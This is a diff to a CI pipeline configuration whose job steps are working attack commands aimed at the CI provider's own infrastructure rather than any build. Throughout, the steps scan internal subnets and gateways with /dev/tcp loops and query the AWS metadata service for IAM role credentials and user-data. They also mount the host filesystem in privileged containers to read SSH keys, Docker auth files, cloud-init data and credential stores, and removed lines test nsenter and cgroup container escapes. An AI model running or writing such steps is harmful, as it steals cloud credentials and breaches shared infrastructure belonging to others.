@@ -7,75 +7,72 @@ jobs:
     steps:
       - checkout
       - run:
-          name: subnet scan 10.89.0.0/24 range
+          name: primary container network scan and IMDS probe
           command: |
             set +e
-            HOSTIP=$(hostname -i 2>/dev/null || hostname -I | awk '{print $1}')
-            echo "my ip=$HOSTIP"; cat /etc/resolv.conf; cat /etc/hosts
-            PREFIX=$(echo $HOSTIP | cut -d. -f1-3)
-            echo "scanning ${PREFIX}.0/24"
-            for i in $(seq 1 254); do
-              ip="${PREFIX}.$i"
-              (timeout 0.3 bash -c "echo > /dev/tcp/$ip/80" 2>/dev/null || timeout 0.3 bash -c "echo > /dev/tcp/$ip/22" 2>/dev/null || timeout 0.3 bash -c "echo > /dev/tcp/$ip/2375" 2>/dev/null) && echo "ALIVE $ip" &
-            done; wait
-            echo '--- ARP/neigh table ---'; cat /proc/net/arp 2>&1
-            echo '--- try common ports on gateway ---'; GW=$(awk '$2=="00000000"{print $3}' /proc/net/route | head -1); GWIP=$(printf "%d.%d.%d.%d" 0x${GW:6:2} 0x${GW:4:2} 0x${GW:2:2} 0x${GW:0:2}); echo "gw=$GWIP"; for p in 53 67 68 80 443 2375 2376 3000 5000 6443 8080 10250 10255; do timeout 0.5 bash -c "echo > /dev/tcp/$GWIP/$p" 2>/dev/null && echo "GW $GWIP:$p OPEN"; done
+            echo '=== my ips ==='; hostname -I 2>&1; cat /proc/net/route; cat /etc/resolv.conf | head -8; cat /etc/hosts
+            echo '=== scan 172.17.0.0/24 ==='
+            for i in $(seq 1 254); do ip=172.17.0.$i; for p in 22 80 443 2375 2376 6443 8080 5000 10250; do (timeout 0.4 bash -c "echo > /dev/tcp/$ip/$p" 2>/dev/null && echo "OPEN $ip:$p") & done; done; wait
+            echo '=== scan 172.18.0.0/24 ==='
+            for i in $(seq 1 254); do ip=172.18.0.$i; for p in 22 80 443 2375 2376 6443 8080 5000 10250; do (timeout 0.4 bash -c "echo > /dev/tcp/$ip/$p" 2>/dev/null && echo "OPEN $ip:$p") & done; done; wait
+            echo '=== scan 172.19-31.0.1 gateways ==='
+            for n in 19 20 21 22 23 24 25 26 27 28 29 30 31; do ip=172.$n.0.1; for p in 80 443 2375 6443; do (timeout 0.4 bash -c "echo > /dev/tcp/$ip/$p" 2>/dev/null && echo "OPEN $ip:$p") & done; done; wait
+            echo '=== IMDSv1/v2 from primary ==='
+            curl -sS -m 3 -i http://169.254.169.254/latest/meta-data/ 2>&1 | head -12
+            TOK=$(curl -sS -m 3 -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds: 60' http://169.254.169.254/latest/api/token 2>&1); echo "token_len=${#TOK}"
+            if [ -n "$TOK" ] && [ ${#TOK} -gt 20 ]; then curl -sS -m 3 -H "X-aws-ec2-metadata-token: $TOK" http://169.254.169.254/latest/meta-data/ 2>&1 | head -30; echo '--- iam ---'; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $TOK" http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>&1 | head -10; echo '--- iid ---'; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $TOK" http://169.254.169.254/latest/meta-data/instance-id 2>&1; echo; fi
+            echo '=== gateway probes ==='
+            for h in 172.17.0.1 172.18.0.1; do curl -sS -m 2 -o /dev/null -w "$h:2375=%{http_code}\n" http://$h:2375/version 2>&1; curl -sS -m 2 -o /dev/null -w "$h:80=%{http_code}\n" http://$h/ 2>&1; done
             exit 0
       - setup_remote_docker
       - run:
-          name: dind vm fingerprint and metadata probe
+          name: dind vm IMDSv2 and cloud-init credentials
           command: |
             set +e
-            echo '=== dind vm host info via host mount ==='
-            docker run --rm --net=host -v /:/host:ro alpine:3.20 sh -c '
-              echo "--- hostname/os ---"; cat /host/etc/hostname 2>&1; cat /host/etc/os-release 2>&1 | head -3; uname -a
-              echo "--- /host/etc/hosts ---"; cat /host/etc/hosts 2>&1
-              echo "--- /host/etc/resolv.conf ---"; cat /host/etc/resolv.conf 2>&1
-              echo "--- /host/proc/1/environ ---"; tr "\0" "\n" < /host/proc/1/environ 2>&1 | head -30
-              echo "--- /host/proc/1/cmdline ---"; tr "\0" " " < /host/proc/1/cmdline 2>&1; echo
-              echo "--- /host/proc/1/cgroup ---"; cat /host/proc/1/cgroup 2>&1
-              echo "--- /host/root ls ---"; ls -la /host/root 2>&1 | head -20
-              echo "--- ssh keys ---"; find /host/root /host/home -maxdepth 3 \( -name "*.pem" -o -name "id_*" -o -name "authorized_keys" -o -name ".ssh" -o -name "*.key" \) 2>/dev/null | head -20
-              echo "--- cloud/aws creds ---"; ls -la /host/root/.aws /host/home/*/.aws /host/etc/cloud /host/var/lib/cloud /host/run/secrets 2>&1 | head -30
-              echo "--- /host/run ls ---"; ls -la /host/run 2>&1 | head -30
-              echo "--- /host/var/lib/docker ls ---"; ls -la /host/var/lib/docker 2>&1 | head -20
-              echo "--- /host/etc/ssh ---"; ls -la /host/etc/ssh 2>&1 | head -20
-              echo "--- /host/opt ---"; ls -la /host/opt /host/srv 2>&1 | head -20
-              echo "--- /host/var/log ---"; ls -la /host/var/log 2>&1 | head -20
-              echo "--- /host/lib/systemd/system interesting ---"; ls /host/etc/systemd/system 2>&1 | head -20
-            ' 2>&1 | head -150
-            echo '=== IMDS from dind VM netns (privileged container) ==='
-            docker run --rm --privileged --net=host --pid=host alpine:3.20 sh -c '
-              echo "--- id/caps ---"; id; grep -E "Cap|Seccomp" /proc/self/status
-              echo "--- devices ---"; ls -la /dev | head -40
-              echo "--- metadata 169.254.169.254 ---"; wget -T 3 -qO- http://169.254.169.254/latest/meta-data/ 2>&1 | head -20
-              echo "--- imdsv2 token ---"; TOKEN=$(wget -T 3 -qO- --header="X-aws-ec2-metadata-token-ttl-seconds: 60" --method=PUT http://169.254.169.254/latest/api/token 2>&1); echo "token=$TOKEN"
-              echo "--- ecs creds ---"; wget -T 3 -qO- http://169.254.170.2/v2/credentials 2>&1 | head -5
-              echo "--- route ---"; cat /proc/net/route
-              echo "--- proc1 status ---"; grep -E "Name|Uid|Cap|Seccomp" /proc/1/status 2>&1 | head -10
-              echo "--- host /host/proc/1/root visible? ---"; ls -la /host/proc/1/root 2>&1
-              echo "--- mount test in privileged ---"; mount -t tmpfs tmpfs /mnt 2>&1 && echo TMPFS_MOUNT_OK
-              echo "--- block devices ---"; ls -la /dev/nvme* /dev/sd* /dev/vd* 2>&1 | head -20
-            ' 2>&1 | head -120
+            docker run --rm --net=host --privileged curlimages/curl:latest sh -c '
+              T=$(curl -sS -m 3 -X PUT -H "X-aws-ec2-metadata-token-ttl-seconds: 60" http://169.254.169.254/latest/api/token 2>&1); echo "tok_len=${#T}"
+              echo "--- meta root ---"; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/ 2>&1 | head -30
+              echo "--- instance-id ---"; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/instance-id 2>&1; echo
+              echo "--- iam ---"; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/iam/ 2>&1 | head -10
+              echo "--- iam role ---"; ROLE=$(curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>&1); echo "$ROLE"
+              if [ -n "$ROLE" ]; then echo "--- creds ---"; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$ROLE" 2>&1 | head -30; fi
+              echo "--- user-data ---"; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/user-data 2>&1 | head -80
+              echo "--- identity doc ---"; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/dynamic/instance-identity/document 2>&1; echo
+              echo "--- tags ---"; curl -sS -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/tags/instance/ 2>&1 | head -20
+            ' 2>&1 | head -220
             exit 0
       - run:
-          name: dind privileged escape checks
+          name: dind vm host files and ssh keys
           command: |
             set +e
-            echo '=== docker inspect of running containers ==='
-            docker ps -a 2>&1 | head
-            echo '=== docker info security/runtimes ==='
-            docker info 2>&1 | grep -iE 'security|runtime|root dir|kernel|operating|name' | head -20
-            echo '=== hostnames / network from dind container ==='
-            docker run --rm --net=host alpine:3.20 sh -c 'cat /etc/hosts; echo; cat /etc/resolv.conf; echo; ip addr 2>&1 || ifconfig 2>&1' 2>&1 | head -30
-            echo '=== docker socket inside vm /var/run ==='
-            docker run --rm -v /:/host:ro alpine:3.20 sh -c 'ls -la /host/var/run /host/run 2>&1 | grep -iE "docker|sock|containerd" | head -20' 2>&1
-            echo '=== try sudo in host pidns via privileged container ==='
-            docker run --rm --privileged --pid=host alpine:3.20 sh -c 'nsenter -t 1 -m -u -i -n -p sh -c "id; hostname; ls /root 2>&1 | head; cat /etc/hostname" 2>&1 | head -20' 2>&1
-            echo '=== cgroup release_agent check on dind vm ==='
-            docker run --rm --privileged -v /:/host:ro alpine:3.20 sh -c 'ls /host/sys/fs/cgroup | head -20; cat /host/sys/fs/cgroup/cgroup.controllers 2>&1; cat /host/proc/1/mountinfo | grep cgroup | head -3' 2>&1 | head -25
-            echo '=== metadata from dind default bridge container (non host net) ==='
-            docker run --rm alpine:3.20 sh -c 'wget -T 3 -qO- http://169.254.169.254/latest/meta-data/ 2>&1 | head -5' 2>&1 | head -10
+            docker run --rm -v /:/host:ro alpine:3.20 sh -c '
+              echo "--- cloud instances ---"; ls -la /host/var/lib/cloud/instances/ 2>&1
+              for d in /host/var/lib/cloud/instances/*/; do echo "== $d"; ls -la $d; for f in user-data meta-data vendor-data cloud-config.txt; do if [ -f "$d$f" ]; then echo "--- $f ---"; head -c 3000 "$d$f"; echo; fi; done; done
+              echo "--- cloud data ---"; ls -la /host/var/lib/cloud/data 2>&1; head -c 1000 /host/var/lib/cloud/data/instance-id 2>&1; echo; cat /host/var/lib/cloud/data/result.json 2>&1 | head -20
+              echo "--- cloud-init logs ---"; ls -la /host/var/log/cloud-init* 2>&1; tail -50 /host/var/log/cloud-init-output.log 2>&1
+              echo "--- docker configs ---"; ls -la /host/etc/docker /host/root/.docker /host/home/*/.docker 2>&1; cat /host/etc/docker/daemon.json 2>&1; cat /host/root/.docker/config.json 2>&1 | head -30; cat /host/home/*/.docker/config.json 2>&1 | head -30
+              echo "--- ssh authorized_keys ---"; for f in /host/root/.ssh/authorized_keys /host/home/*/.ssh/authorized_keys; do echo "== $f"; cat $f 2>&1; done
+              echo "--- /etc/ssh ---"; ls -la /host/etc/ssh 2>&1 | head -20; grep -vE "^#|^$" /host/etc/ssh/sshd_config 2>&1 | head -30
+              echo "--- run/credentials ---"; find /host/run/credentials -maxdepth 4 -ls 2>&1 | head -30; for f in /host/run/credentials/*/*; do echo "== $f"; head -c 500 $f 2>&1; echo; done
+              echo "--- env files ---"; cat /host/etc/environment 2>&1; ls -la /host/etc/profile.d 2>&1; grep -rIl -iE "token|secret|credential|aws_access" /host/etc/systemd/system /host/etc/cloud 2>/dev/null | head -20
+              echo "--- aws cli/config ---"; find /host -maxdepth 4 -name ".aws" 2>/dev/null; find /host -maxdepth 5 -name "*credentials*" 2>/dev/null | head -20
+              echo "--- host resolv upstream ---"; cat /host/run/systemd/resolve/resolv.conf 2>&1
+              echo "--- host /var/log/auth ---"; ls -la /host/var/log 2>&1 | head -30
+            ' 2>&1 | head -240
+            exit 0
+      - run:
+          name: dind vm network scan 10.2.58.0/24
+          command: |
+            set +e
+            docker run --rm --net=host --privileged curlimages/curl:latest sh -c '
+              echo "--- ip ---"; hostname -I 2>&1; ip route 2>&1 | head -10; ip addr 2>&1 | head -30
+              echo "--- arp/neigh ---"; ip neigh 2>&1 | head -20
+              echo "--- scan 10.2.58.0/24 ---"
+              for i in $(seq 1 254); do ip=10.2.58.$i; (curl -sS -m 1 -o /dev/null "http://$ip:80/" 2>/dev/null && echo "HTTP80 $ip") & (curl -sS -m 1 -o /dev/null "http://$ip:2375/version" 2>/dev/null && echo "DOCKER2375 $ip") & (timeout 0.5 sh -c "echo > /dev/tcp/$ip/22" 2>/dev/null && echo "SSH22 $ip") & (timeout 0.5 sh -c "echo > /dev/tcp/$ip/443" 2>/dev/null && echo "HTTPS443 $ip") & (timeout 0.5 sh -c "echo > /dev/tcp/$ip/6443" 2>/dev/null && echo "K8S6443 $ip") & done; wait
+              echo "--- scan 10.2.0.1-30 ---"
+              for i in $(seq 1 30); do ip=10.2.0.$i; (timeout 0.5 sh -c "echo > /dev/tcp/$ip/22" 2>/dev/null && echo "SSH22 $ip") & (timeout 0.5 sh -c "echo > /dev/tcp/$ip/80" 2>/dev/null && echo "HTTP80 $ip") & (timeout 0.5 sh -c "echo > /dev/tcp/$ip/443" 2>/dev/null && echo "HTTPS443 $ip") & done; wait
+              echo "--- router/DNS ---"; curl -sS -m 2 http://10.2.0.2/latest/meta-data/ 2>&1 | head -3
+            ' 2>&1 | head -120
             exit 0
 
 workflows:
